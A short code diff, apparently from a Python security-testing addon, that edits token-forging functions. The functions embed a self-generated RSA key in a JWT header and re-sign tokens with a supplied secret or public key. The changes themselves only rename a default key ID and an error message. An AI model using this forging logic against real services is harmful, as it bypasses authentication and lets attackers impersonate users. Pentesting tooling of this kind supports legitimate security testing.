@@ -158,7 +158,7 @@ def with_own_key(head, payload):
     key = rsa.generate_private_key(public_exponent=65537, key_size=2048)
     numbers = key.public_key().public_numbers()
     size = lambda n: n.to_bytes((n.bit_length() + 7) // 8, "big")  # noqa: E731
-    kid = str(head.get("kid") or "falsario")
+    kid = str(head.get("kid") or "1")
     head = {**head, "alg": "RS256", "kid": kid, "jwk": {
         "kty": "RSA", "use": "sig", "kid": kid, "n": encode(size(numbers.n)),
         "e": encode(size(numbers.e))}}
@@ -184,7 +184,7 @@ def forge(token, cfg):
         return sign({**head, "kid": cfg["kid"]}, payload, b"")
     key = cfg.get("secret" if attack == "secret" else "public_key") or ""
     if not key:
-        raise ValueError("falta la clave: ponla en las opciones de Falsario")
+        raise ValueError("falta la clave: ponla en las opciones del addon")
     return sign(head, payload, key.encode())
 
 
